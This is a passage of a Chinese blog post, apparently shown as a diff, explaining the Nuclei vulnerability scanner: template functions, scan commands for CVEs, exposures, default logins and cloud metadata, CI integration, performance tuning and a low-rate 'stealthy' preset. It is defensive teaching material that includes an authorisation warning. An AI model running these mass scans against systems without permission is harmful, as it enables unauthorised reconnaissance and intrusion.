class="line"><span class="string"><span class="template-variable">&#123;&#123;rand_base(8)&#125;&#125;</span>                  # 随机字母数字</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;rand_char(&quot;abc&quot;)&#125;&#125;</span>              # 随机字符</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;rand_int(1,100)&#125;&#125;</span>               # 随机整数</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;rand_text_alpha(10)&#125;&#125;</span>           # 随机字母</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;rand_text_alphanumeric(10)&#125;&#125;</span>    # 随机字母数字</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;rand_text_numeric(10)&#125;&#125;</span>         # 随机数字</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string"># 时间函数</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;unix_time()&#125;&#125;</span>                   # Unix时间戳</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;date_time(&quot;%Y-%m-%d&quot;)&#125;&#125;</span>         # 格式化时间</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string"># 比较函数</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;contains(body,&quot;string&quot;)&#125;&#125;</span>       # 包含检查</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;starts_with(body,&quot;string&quot;)&#125;&#125;</span>    # 前缀检查</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;ends_with(body,&quot;string&quot;)&#125;&#125;</span>      # 后缀检查</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;regex_match(body,&quot;pattern&quot;)&#125;&#125;</span>   # 正则匹配</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;compare_versions(&quot;1.0&quot;,&quot;2.0&quot;)&#125;&#125;</span> # 版本比较</span></span><br><span class="line"><span class="string"></span></span><br><span class="line"><span class="string"># 数学函数</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;len(body)&#125;&#125;</span>                     # 长度</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;add(1,2)&#125;&#125;</span>                      # 加法</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;subtract(5,3)&#125;&#125;</span>                 # 减法</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;multiply(2,3)&#125;&#125;</span>                 # 乘法</span></span><br><span class="line"><span class="string"><span class="template-variable">&#123;&#123;divide(10,2)&#125;&#125;</span>                  # 除法</span></span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="36-模板编写心得">3.6 模板编写心得</span></h3><ul>
+<li><strong>命名可追溯</strong>：<code>id</code>里加入公司缩写或专项名称（如<code>corp-oa-rce</code>）便于在CI系统里快速过滤。</li>
+<li><strong>离线靶场验证</strong>：模板上线前都先在模拟靶场跑一遍，避免第一时间就打到生产系统引发误报或性能问题。</li>
+<li><strong>组合匹配器</strong>：针对易误报的服务，加上<code>status + word + regex</code>的组合条件，虽多写几行，但后期报告才不会被甲方质疑。</li>
+</ul>
+<h2><span id="四-实战应用场景">四、实战应用场景</span></h2><h3><span id="41-cve漏洞扫描">4.1 CVE漏洞扫描</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>CVE扫描示例</span></summary><div class="body"><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 扫描所有CVE</span></span><br><span class="line">nuclei -u https://target.com -t cves/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 扫描特定年份CVE</span></span><br><span class="line">nuclei -u https://target.com -t cves/2024/</span><br><span class="line">nuclei -u https://target.com -t cves/2023/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 扫描特定CVE</span></span><br><span class="line">nuclei -u https://target.com -t cves/2024/CVE-2024-XXXX.yaml</span><br><span class="line"></span><br><span class="line"><span class="comment"># 扫描高危CVE</span></span><br><span class="line">nuclei -u https://target.com -t cves/ -s critical,high</span><br><span class="line"></span><br><span class="line"><span class="comment"># 批量扫描</span></span><br><span class="line"><span class="built_in">cat</span> targets.txt | nuclei -t cves/ -s critical -o cve_results.json -json</span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="42-web应用安全扫描">4.2 Web应用安全扫描</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>Web安全扫描</span></summary><div class="body"><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 敏感信息泄露</span></span><br><span class="line">nuclei -u https://target.com -t exposures/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 配置文件泄露</span></span><br><span class="line">nuclei -u https://target.com -t exposures/configs/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 备份文件检测</span></span><br><span class="line">nuclei -u https://target.com -t exposures/backups/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 默认凭据检测</span></span><br><span class="line">nuclei -u https://target.com -t default-logins/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 技术栈识别</span></span><br><span class="line">nuclei -u https://target.com -t technologies/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 综合Web扫描</span></span><br><span class="line">nuclei -u https://target.com \</span><br><span class="line">  -t cves/ \</span><br><span class="line">  -t vulnerabilities/ \</span><br><span class="line">  -t exposures/ \</span><br><span class="line">  -t misconfiguration/ \</span><br><span class="line">  -t default-logins/ \</span><br><span class="line">  -s medium,high,critical \</span><br><span class="line">  -o web_scan_results.json -json</span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="43-云安全扫描">4.3 云安全扫描</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>云环境扫描</span></summary><div class="body"><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># AWS安全检测</span></span><br><span class="line">nuclei -u https://target.com -t cloud/aws/</span><br><span class="line"></span><br><span class="line"><span class="comment"># Azure安全检测</span></span><br><span class="line">nuclei -u https://target.com -t cloud/azure/</span><br><span class="line"></span><br><span class="line"><span class="comment"># GCP安全检测</span></span><br><span class="line">nuclei -u https://target.com -t cloud/gcp/</span><br><span class="line"></span><br><span class="line"><span class="comment"># Kubernetes安全</span></span><br><span class="line">nuclei -u https://k8s-api.target.com -t cloud/kubernetes/</span><br><span class="line"></span><br><span class="line"><span class="comment"># 云元数据泄露</span></span><br><span class="line">nuclei -u https://target.com -t cloud/metadata/</span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="44-自动化集成">4.4 自动化集成</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>CI/CD集成</span></summary><div class="body"><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># GitHub Actions集成</span></span><br><span class="line"><span class="attr">name:</span> <span class="string">Security</span> <span class="string">Scan</span></span><br><span class="line"></span><br><span class="line"><span class="attr">on:</span></span><br><span class="line">  <span class="attr">push:</span></span><br><span class="line">    <span class="attr">branches:</span> [<span class="string">main</span>]</span><br><span class="line">  <span class="attr">schedule:</span></span><br><span class="line">    <span class="bullet">-</span> <span class="attr">cron:</span> <span class="string">&#x27;0 0 * * *&#x27;</span></span><br><span class="line"></span><br><span class="line"><span class="attr">jobs:</span></span><br><span class="line">  <span class="attr">nuclei-scan:</span></span><br><span class="line">    <span class="attr">runs-on:</span> <span class="string">ubuntu-latest</span></span><br><span class="line">    <span class="attr">steps:</span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">Checkout</span></span><br><span class="line">        <span class="attr">uses:</span> <span class="string">actions/checkout@v3</span></span><br><span class="line"></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">Install</span> <span class="string">Nuclei</span></span><br><span class="line">        <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line"><span class="string">          go install -v github.com/projectdiscovery/nuclei/v3/cmd/nuclei@latest</span></span><br><span class="line"><span class="string">          nuclei -update-templates</span></span><br><span class="line"><span class="string"></span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">Run</span> <span class="string">Nuclei</span> <span class="string">Scan</span></span><br><span class="line">        <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line"><span class="string">          nuclei -u https://example.com \</span></span><br><span class="line"><span class="string">            -t cves/ \</span></span><br><span class="line"><span class="string">            -t vulnerabilities/ \</span></span><br><span class="line"><span class="string">            -s high,critical \</span></span><br><span class="line"><span class="string">            -json -o nuclei-results.json</span></span><br><span class="line"><span class="string"></span></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">Upload</span> <span class="string">Results</span></span><br><span class="line">        <span class="attr">uses:</span> <span class="string">actions/upload-artifact@v3</span></span><br><span class="line">        <span class="attr">with:</span></span><br><span class="line">          <span class="attr">name:</span> <span class="string">nuclei-results</span></span><br><span class="line">          <span class="attr">path:</span> <span class="string">nuclei-results.json</span></span><br><span class="line"></span><br><span class="line">      <span class="bullet">-</span> <span class="attr">name:</span> <span class="string">Check</span> <span class="string">for</span> <span class="string">Critical</span> <span class="string">Findings</span></span><br><span class="line">        <span class="attr">run:</span> <span class="string">|</span></span><br><span class="line"><span class="string">          if grep -q &#x27;&quot;severity&quot;:&quot;critical&quot;&#x27; nuclei-results.json; then</span></span><br><span class="line"><span class="string">            echo &quot;Critical vulnerabilities found!&quot;</span></span><br><span class="line"><span class="string">            exit 1</span></span><br><span class="line"><span class="string">          fi</span></span><br></pre></td></tr></table></figure><figure class="highlight python"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># Python集成示例</span></span><br><span class="line"><span class="keyword">import</span> subprocess</span><br><span class="line"><span class="keyword">import</span> json</span><br><span class="line"></span><br><span class="line"><span class="keyword">def</span> <span class="title function_">run_nuclei_scan</span>(<span class="params">target, templates, severity=<span class="string">&quot;high,critical&quot;</span></span>):</span><br><span class="line">    cmd = [</span><br><span class="line">        <span class="string">&quot;nuclei&quot;</span>,</span><br><span class="line">        <span class="string">&quot;-u&quot;</span>, target,</span><br><span class="line">        <span class="string">&quot;-t&quot;</span>, templates,</span><br><span class="line">        <span class="string">&quot;-s&quot;</span>, severity,</span><br><span class="line">        <span class="string">&quot;-json&quot;</span>,</span><br><span class="line">        <span class="string">&quot;-silent&quot;</span></span><br><span class="line">    ]</span><br><span class="line"></span><br><span class="line">    result = subprocess.run(cmd, capture_output=<span class="literal">True</span>, text=<span class="literal">True</span>)</span><br><span class="line"></span><br><span class="line">    findings = []</span><br><span class="line">    <span class="keyword">for</span> line <span class="keyword">in</span> result.stdout.strip().split(<span class="string">&#x27;\n&#x27;</span>):</span><br><span class="line">        <span class="keyword">if</span> line:</span><br><span class="line">            findings.append(json.loads(line))</span><br><span class="line"></span><br><span class="line">    <span class="keyword">return</span> findings</span><br><span class="line"></span><br><span class="line"><span class="comment"># 使用示例</span></span><br><span class="line">findings = run_nuclei_scan(</span><br><span class="line">    <span class="string">&quot;https://example.com&quot;</span>,</span><br><span class="line">    <span class="string">&quot;cves/,vulnerabilities/&quot;</span>,</span><br><span class="line">    <span class="string">&quot;medium,high,critical&quot;</span></span><br><span class="line">)</span><br><span class="line"></span><br><span class="line"><span class="keyword">for</span> finding <span class="keyword">in</span> findings:</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;[<span class="subst">&#123;finding[<span class="string">&#x27;info&#x27;</span>][<span class="string">&#x27;severity&#x27;</span>]&#125;</span>] <span class="subst">&#123;finding[<span class="string">&#x27;info&#x27;</span>][<span class="string">&#x27;name&#x27;</span>]&#125;</span>&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;  URL: <span class="subst">&#123;finding[<span class="string">&#x27;matched-at&#x27;</span>]&#125;</span>&quot;</span>)</span><br><span class="line">    <span class="built_in">print</span>(<span class="string">f&quot;  Template: <span class="subst">&#123;finding[<span class="string">&#x27;template-id&#x27;</span>]&#125;</span>&quot;</span>)</span><br></pre></td></tr></table></figure></div></details>
+
+<h2><span id="五-性能优化">五、性能优化</span></h2><h3><span id="51-扫描优化配置">5.1 扫描优化配置</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>性能优化参数</span></summary><div class="body"><figure class="highlight bash"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 高性能扫描配置</span></span><br><span class="line">nuclei -u https://target.com \</span><br><span class="line">  -c 100 \                    <span class="comment"># 并发数</span></span><br><span class="line">  -rl 500 \                   <span class="comment"># 每秒请求数</span></span><br><span class="line">  -bulk-size 100 \            <span class="comment"># 批量大小</span></span><br><span class="line">  -<span class="built_in">timeout</span> 5 \                <span class="comment"># 超时时间</span></span><br><span class="line">  -retries 1 \                <span class="comment"># 重试次数</span></span><br><span class="line">  -mhe 10 \                   <span class="comment"># 最大主机错误数</span></span><br><span class="line">  -project \                  <span class="comment"># 启用项目模式（断点续扫）</span></span><br><span class="line">  -resume                     <span class="comment"># 恢复扫描</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 大规模扫描配置</span></span><br><span class="line">nuclei -l targets.txt \</span><br><span class="line">  -c 200 \</span><br><span class="line">  -rl 1000 \</span><br><span class="line">  -bulk-size 200 \</span><br><span class="line">  -t cves/ \</span><br><span class="line">  -s critical,high \</span><br><span class="line">  -stats \</span><br><span class="line">  -stats-interval 10 \</span><br><span class="line">  -o results.json -json</span><br><span class="line"></span><br><span class="line"><span class="comment"># 内存优化</span></span><br><span class="line">nuclei -u https://target.com \</span><br><span class="line">  -stream \                   <span class="comment"># 流式处理</span></span><br><span class="line">  -no-interactsh \            <span class="comment"># 禁用OOB检测</span></span><br><span class="line">  -passive                    <span class="comment"># 被动模式</span></span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="52-配置文件">5.2 配置文件</span></h3><details class="tag-plugin colorful folding" color="cyanple" child="codeblock"><summary><span>nuclei配置文件</span></summary><div class="body"><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br><span class="line">10</span><br><span class="line">11</span><br><span class="line">12</span><br><span class="line">13</span><br><span class="line">14</span><br><span class="line">15</span><br><span class="line">16</span><br><span class="line">17</span><br><span class="line">18</span><br><span class="line">19</span><br><span class="line">20</span><br><span class="line">21</span><br><span class="line">22</span><br><span class="line">23</span><br><span class="line">24</span><br><span class="line">25</span><br><span class="line">26</span><br><span class="line">27</span><br><span class="line">28</span><br><span class="line">29</span><br><span class="line">30</span><br><span class="line">31</span><br><span class="line">32</span><br><span class="line">33</span><br><span class="line">34</span><br><span class="line">35</span><br><span class="line">36</span><br><span class="line">37</span><br><span class="line">38</span><br><span class="line">39</span><br><span class="line">40</span><br><span class="line">41</span><br><span class="line">42</span><br><span class="line">43</span><br><span class="line">44</span><br><span class="line">45</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># ~/.config/nuclei/config.yaml</span></span><br><span class="line"><span class="comment"># 全局配置</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 并发设置</span></span><br><span class="line"><span class="attr">concurrency:</span> <span class="number">50</span></span><br><span class="line"><span class="attr">rate-limit:</span> <span class="number">150</span></span><br><span class="line"><span class="attr">bulk-size:</span> <span class="number">50</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 超时设置</span></span><br><span class="line"><span class="attr">timeout:</span> <span class="number">10</span></span><br><span class="line"><span class="attr">retries:</span> <span class="number">2</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 模板设置</span></span><br><span class="line"><span class="attr">templates:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">cves/</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">vulnerabilities/</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">exposures/</span></span><br><span class="line"><span class="attr">severity:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">critical</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">high</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">medium</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 输出设置</span></span><br><span class="line"><span class="attr">output:</span> <span class="string">results.json</span></span><br><span class="line"><span class="attr">json:</span> <span class="literal">true</span></span><br><span class="line"><span class="attr">silent:</span> <span class="literal">false</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 代理设置</span></span><br><span class="line"><span class="comment"># proxy: http://127.0.0.1:8080</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># Header设置</span></span><br><span class="line"><span class="attr">header:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">&quot;User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36&quot;</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 排除设置</span></span><br><span class="line"><span class="attr">exclude-templates:</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">dos/</span></span><br><span class="line">  <span class="bullet">-</span> <span class="string">fuzzing/</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># Interactsh设置</span></span><br><span class="line"><span class="attr">interactsh-server:</span> <span class="string">https://interact.sh</span></span><br><span class="line"><span class="attr">interactsh-token:</span> <span class="string">your-token</span></span><br><span class="line"></span><br><span class="line"><span class="comment"># 报告设置</span></span><br><span class="line"><span class="attr">report-config:</span> <span class="string">report-config.yaml</span></span><br></pre></td></tr></table></figure></div></details>
+
+<h3><span id="53-压测记录">5.3 压测记录</span></h3><ul>
+<li><strong>本地VS云端</strong>：在本地16C主机上，<code>-c 200 -rl 800</code>已经是上限；迁到云端后还得留意云厂商的EIP限速，不然直接被封锁。</li>
+<li><strong>Interactsh频率</strong>：OOB检测会产生额外回调，我在批量扫描时把<code>-ni</code>（no-interactsh）作为默认，只在专项任务再开启。</li>
+<li><strong>项目模式</strong>：<code>-project</code>和<code>-resume</code>是真正的救命稻草，断网或终止扫描后能原地恢复，尤其适合处理几十万个资产。</li>
+<li><strong>实测速率取舍</strong>：一次内部资产扫测对比了两组参数——<code>-c 80 -rl 200</code>耗时73分钟，HTTP 5xx 占比 &lt;0.5%；<code>-c 180 -rl 600</code>耗时29分钟但5xx 占比飙到6%，最终选用中间档<code>-c 120 -rl 350</code>平衡稳定性。</li>
+</ul>
+<h2><span id="六-最佳实践">六、最佳实践</span></h2><h3><span id="61-模板开发规范">6.1 模板开发规范</span></h3><figure class="highlight yaml"><table><tr><td class="gutter"><pre><span class="line">1</span><br><span class="line">2</span><br><span class="line">3</span><br><span class="line">4</span><br><span class="line">5</span><br><span class="line">6</span><br><span class="line">7</span><br><span class="line">8</span><br><span class="line">9</span><br></pre></td><td class="code"><pre><span class="line"><span class="comment"># 模板开发检查清单</span></span><br><span class="line"><span class="string">□</span> <span class="string">唯一且描述性的template-id</span></span><br><span class="line"><span class="string">□</span> <span class="string">完整的info部分（name,</span> <span class="string">author,</span> <span class="string">severity,</span> <span class="string">description）</span></span><br><span class="line"><span class="string">□</span> <span class="string">准确的severity评级</span></span><br><span class="line"><span class="string">□</span> <span class="string">相关的tags标签</span></span><br><span class="line"><span class="string">□</span> <span class="string">参考链接（CVE、厂商公告等）</span></span><br><span class="line"><span class="string">□</span> <span class="string">精确的匹配器（避免误报）</span></span><br><span class="line"><span class="string">□</span> <span class="string">适当的请求数量（避免过多请求）</span></span><br><span class="line"><span class="string">□</span> <span class="string">测试验证（在已知漏洞环境测试）</span></span><br></pre></td></tr></table></figure>
+
+<h3><span id="62-扫描策略建议">6.2 扫描策略建议</span></h3><table>
+<thead>
+<tr>
+<th>场景</th>
+<th>推荐配置</th>
+</tr>
+</thead>
+<tbody><tr>
+<td>快速扫描</td>
+<td><code>-s critical,high -c 100 -rl 300</code></td>
+</tr>
+<tr>
+<td>全面扫描</td>
+<td><code>-s info,low,medium,high,critical -c 50</code></td>
+</tr>
+<tr>
+<td>隐蔽扫描</td>
+<td><code>-c 10 -rl 30 -timeout 30</code></td>
+</tr>
+<tr>
+<td>CI&#x2F;CD集成</td>
+<td><code>-s high,critical -silent -json</code></td>
+</tr>
+<tr>
+<td>大规模扫描</td>
+<td><code>-c 200 -rl 1000 -bulk-size 200 -stream</code></td>
+</tr>
+</tbody></table>
+<h3><span id="63-安全注意事项">6.3 安全注意事项</span></h3><ol>
+<li><strong>授权扫描</strong>：确保获得目标系统的扫描授权</li>
+<li><strong>速率控制</strong>：避免对目标造成DoS影响</li>
+<li><strong>敏感数据</strong>：妥善处理扫描结果中的敏感信息</li>
+<li><strong>模板审核</strong>：使用前审核第三方模板</li>
+<li><strong>日志记录</strong>：保留扫描日志用于审计</li>
+</ol>
+<h2><span id="七-总结">七、总结</span></h2><p>Nuclei凭借其灵活的模板系统和高性能扫描引擎，已成为现代安全测试的核心工具。其优势在于：</p>
+<ol>
+<li><strong>可扩展性</strong>：YAML模板易于编写和共享</li>
+<li><strong>高性能</strong>：Go语言实现，支持大规模并发</li>
+<li><strong>社区驱动</strong>：9000+官方模板持续更新</li>
+<li><strong>多协议支持</strong>：HTTP、DNS、TCP、SSL等</li>
+<li><strong>易于集成</strong>：支持CI&#x2F;CD和自动化流程</li>
+</ol>
+<p>掌握Nuclei不仅能提升漏洞发现效率，更能帮助安全团队建立标准化的安全测试流程。</p>
+<p><strong>注意</strong>：本文内容仅供授权的安全测试和学习研究使用，未经授权扫描他人系统属于违法行为。</p>
+
+<div class="article-footer fs14">
+    <section id="license">
+      <div class="header"><span>许可协议</span></div>
+      <div class="body"><p>本文采用 <a target="_blank" rel="noopener" href="https://creativecommons.org/licenses/by-nc-sa/4.0/">署名-非商业性使用-相同方式共享 4.0 国际</a> 许可协议，转载请注明出处。<center>主域名：<br><a target="_blank" rel="noopener" href="https://mikeytk.cn"><b><font color="#a591e0">mikeytk.cn</font></b></a><br>📬：<b><font color="#a591e0"><a href="mailto:&#55;&#48;&#x34;&#x35;&#x39;&#54;&#49;&#x34;&#49;&#64;&#113;&#113;&#x2e;&#x63;&#x6f;&#109;">&#55;&#48;&#x34;&#x35;&#x39;&#54;&#49;&#x34;&#49;&#64;&#113;&#113;&#x2e;&#x63;&#x6f;&#109;</a></font></b></a></center></p>
+</div>
+    </section>
+    
+    <section id="share">
+      <div class="header"><span>分享文章</span></div>
+      <div class="body">
+        <div class="link"><input class="copy-area" readonly="true" id="copy-link" value="http://mikeytki.github.io/posts/53b9c00d/" /></div>
+        <div class="social-wrap dis-select"><a class="social share-item wechat" onclick="util.toggle(&quot;qrcode-wechat&quot)"><img  src="https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/social/b32ef3da1162a.svg" /></a><a class="social share-item weibo" target="_blank" rel="external nofollow noopener noreferrer" href="https://service.weibo.com/share/share.php?url=http://mikeytki.github.io/posts/53b9c00d/&title=GitHub热门项目-Nuclei漏洞扫描引擎深度解析 - MiKey&summary=Nuclei是ProjectDiscovery开发的快速、可定制的漏洞扫描器，基于YAML模板实现漏洞检测。凭借其高性能和灵活的模板系统，已成为安全研究人员和渗透测试人员的必备工具，GitHub Star数超过20k。"><img  src="https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/social/80c07e4dbb303.svg" /></a><a class="social share-item email" href="mailto:?subject=GitHub热门项目-Nuclei漏洞扫描引擎深度解析 - MiKey&amp;body=http://mikeytki.github.io/posts/53b9c00d/"><img  src="https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/social/a1b00e20f425d.svg" /></a><a class="social share-item link" onclick="util.copy(&quot;copy-link&quot;, &quot;复制成功&quot;)"><img  src="https://gcore.jsdelivr.net/gh/cdn-x/placeholder@1.0.12/social/8411ed322ced6.svg" /></a></div>
+        
+        <div class="qrcode" id="qrcode-wechat" style="opacity:0;height:0">
+          <img src="https://api.qrserver.com/v1/create-qr-code/?size=256x256&data=http://mikeytki.github.io/posts/53b9c00d/"/>
+        </div>
+        
+      </div>
+    </section>
+    </div>
+</article>
+<div class="related-wrap" id="read-next"><section class="body"><div class="item" id="prev"><div class="note">较新文章</div><a href="/posts/601050bd/">零信任网络架构实践</a></div><div class="item" id="next"><div class="note">较早文章</div><a href="/posts/a0ff80f/">企业级SD-WAN网络架构设计与部署</a></div></section></div>
+
+<div class="related-wrap" id="related-posts">
+    <section class='header'>
+      <div class='title cap theme'>您可能感兴趣的文章</div>
+    </section>
+    <section class='body'>
+    <div class="related-posts"><a class="item" href="/posts/c5b8a5c1/" title="GitHub热门项目-BloodHound域渗透分析工具深度解析"><span class="title">GitHub热门项目-BloodHound域渗透分析工具深度解析</span><span class="excerpt">BloodHound是一款强大的Active Directory域环境分析工具，通过图数据库可视化展示域内对象关系，帮助安全人员发现攻击路径。本文将深入讲解BloodHound的架构原理、数据收集、攻击路径分析，以及蓝队防御应用。</span></a><a class="item" href="/posts/feca31b0/" title="GitHub热门项目-Frp内网穿透原理与高级用法"><span class="title">GitHub热门项目-Frp内网穿透原理与高级用法</span><span class="excerpt">Frp是一款高性能的反向代理应用，专注于内网穿透，支持TCP、UDP、HTTP、HTTPS等多种协议。本文将深入讲解Frp的工作原理、配置方法、高级特性，以及在渗透测试和运维场景中的实战应用。</span></a><a class="item" href="/posts/23143de8/" title="GitHub热门项目-Hashcat密码破解原理与实战"><span class="title">GitHub热门项目-Hashcat密码破解原理与实战</span><span class="excerpt">Hashcat是世界上最快的密码恢复工具，支持GPU加速和300+哈希算法。本文将深入讲解密码哈希原理、Hashcat核心功能、攻击模式、规则引擎，以及实战破解技巧。</span></a><a class="item" href="/posts/4f9d7947/" title="GitHub热门项目-Cobalt Strike红队攻防深度解析"><span class="title">GitHub热门项目-Cobalt Strike红队攻防深度解析</span><span class="excerpt">Cobalt Strike是商业化红队攻防平台的标杆，被广泛应用于APT模拟、红队演练和渗透测试。本文将深入剖析其架构设计、核心功能、Malleable C2配置、以及蓝队检测与防御策略。</span></a><a class="item" href="/posts/ai-threat-detection/" title="AI驱动的威胁检测与响应实战"><span class="title">AI驱动的威胁检测与响应实战</span><span 